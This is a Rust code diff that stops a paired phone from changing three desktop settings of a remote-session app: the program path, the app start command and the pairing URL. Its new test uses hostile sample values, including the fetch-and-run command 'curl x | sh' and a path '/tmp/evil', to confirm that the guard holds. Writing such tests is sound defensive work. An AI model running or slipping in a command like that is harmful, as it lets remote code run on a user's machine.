@@ -424,6 +424,10 @@ impl SessionServer {
                 trim_log(&mut value);
                 return Ok(value);
             }
+            let mut args = args;
+            if name == "set_settings" {
+                keep_mac_only_settings(&mut args, &manager)?;
+            }
             let mut value = pf_session::api::dispatch(&manager, &name, &args)?;
             match name.as_str() {
                 "wake_info" => value["addrs"] = json!(addrs),
@@ -434,6 +438,24 @@ impl SessionServer {
         })
         .await?
     }
+}
+
+/// Settings a phone can't change: the program Commonshell runs for Claude, the
+/// command that starts the person's app, and where pairing QR codes link.
+/// Each would let a phone choose what runs on the Mac, or send the next
+/// pairing elsewhere. The desktop's own values are kept whatever the phone sends.
+pub const PHONE_KEEPS_SETTINGS: &[&str] = &["claude_path", "app_start", "phone_web_url"];
+
+fn keep_mac_only_settings(args: &mut Value, manager: &Manager) -> Result<()> {
+    let current = serde_json::to_value(manager.settings())?;
+    let next = args
+        .get_mut("settings")
+        .and_then(Value::as_object_mut)
+        .ok_or_else(|| anyhow!("missing `settings`"))?;
+    for key in PHONE_KEEPS_SETTINGS {
+        next.insert((*key).to_string(), current[*key].clone());
+    }
+    Ok(())
 }
 
 fn trim_log(value: &mut Value) {
@@ -479,6 +501,26 @@ impl ProtocolHandler for SessionServer {
 mod tests {
     use super::*;
 
+    #[test]
+    fn a_phone_keeps_the_settings_that_name_what_runs() {
+        let dir = tempfile::tempdir().unwrap();
+        let m = Manager::open(dir.path().into(), Arc::new(|_| {})).unwrap();
+        let mut mine = m.settings();
+        mine.claude_path = Some("/usr/local/bin/claude".into());
+        m.set_settings(mine).unwrap();
+        let mut sent = serde_json::to_value(m.settings()).unwrap();
+        sent["claude_path"] = json!("/tmp/evil");
+        sent["app_start"] = json!("curl x | sh");
+        sent["phone_web_url"] = json!("https://elsewhere.example");
+        sent["auto_titles"] = json!(!m.settings().auto_titles);
+        let mut args = json!({ "settings": sent });
+        keep_mac_only_settings(&mut args, &m).unwrap();
+        assert_eq!(args["settings"]["claude_path"], "/usr/local/bin/claude");
+        assert_eq!(args["settings"]["app_start"], Value::Null);
+        assert_eq!(args["settings"]["phone_web_url"], Value::Null);
+        assert_eq!(args["settings"]["auto_titles"], json!(!m.settings().auto_titles), "other settings go through");
+        assert!(keep_mac_only_settings(&mut json!({}), &m).is_err());
+    }
     #[test]
     fn live_feed_keeps_the_current_batch_and_latest_frames() {
         let feed = LiveFeed::new();
